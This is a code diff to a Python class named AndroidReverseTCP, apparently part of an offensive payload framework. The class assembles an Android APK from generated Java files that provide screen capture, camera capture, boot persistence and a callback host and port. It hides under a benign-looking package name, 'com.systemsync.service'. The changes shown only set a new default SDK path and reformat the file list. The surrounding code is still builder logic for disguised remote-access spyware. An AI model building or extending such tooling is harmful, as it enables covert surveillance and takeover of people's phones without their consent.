@@ -37,10 +37,13 @@ class AndroidReverseTCP(Payload):
         self.screen_capture = capture.ScreenCapture()
         self.camera = camera.CameraJava()
 
+        # This is the path we are expecting for android-sdk
+        self.android_sdk = Path.home() / "Android" / "Sdk"
+
         self.register_advanced_options(
             [
                 self.opt("PACKAGE", "com.systemsync.service", False, "The package name to use in android payload", self.otype.STRING),
-                self.opt("SDK_PATH", "/opt/android-sdk", False, "The path for android sdk", self.otype.STRING),
+                self.opt("SDK_PATH", self.android_sdk, False, "The path for android sdk", self.otype.STRING),
                 self.opt("JDK_PATH", self.get_linux_jdk21_path(), False, "The JDK version 21 path for apk building", self.otype.STRING),
             ]
         )
@@ -94,13 +97,41 @@ class AndroidReverseTCP(Payload):
         apk_bytes = build_gradle_project(
             manifest_xml=self.android_manifest_xml.generate(package),
             java_files=[
-                JavaFile(package_path=package, filename="MainActivity.java", content=self.main_activity.generate(package)),
-                JavaFile(package_path=package, filename="SyncService.java", content=self.service.generate(package)),
-                JavaFile(package_path=package, filename="ScreenConsentActivity.java", content=self.screen_consent_activity.generate(package)),
-                JavaFile(package_path=package, filename="ScreenCapture.java", content=self.screen_capture.generate(package)),
-                JavaFile(package_path=package, filename="Config.java", content=self.config.generate(host, port, package)),
-                JavaFile(package_path=package, filename="Capture.java", content=self.camera.generate(package)),
-                JavaFile(package_path=package, filename="BootReceiver.java", content=self.android_boot.generate(package)),
+                JavaFile(
+                    package_path=package,
+                    filename="MainActivity.java",
+                    content=self.main_activity.generate(package),
+                ),
+                JavaFile(
+                    package_path=package,
+                    filename="SyncService.java",
+                    content=self.service.generate(package),
+                ),
+                JavaFile(
+                    package_path=package,
+                    filename="ScreenConsentActivity.java",
+                    content=self.screen_consent_activity.generate(package),
+                ),
+                JavaFile(
+                    package_path=package,
+                    filename="ScreenCapture.java",
+                    content=self.screen_capture.generate(package),
+                ),
+                JavaFile(
+                    package_path=package,
+                    filename="Config.java",
+                    content=self.config.generate(host, port, package),
+                ),
+                JavaFile(
+                    package_path=package,
+                    filename="Capture.java",
+                    content=self.camera.generate(package),
+                ),
+                JavaFile(
+                    package_path=package,
+                    filename="BootReceiver.java",
+                    content=self.android_boot.generate(package),
+                ),
             ],
             gradle_version="8.9",
             gradle_files=self.generate_gradle_files(sdk, package),
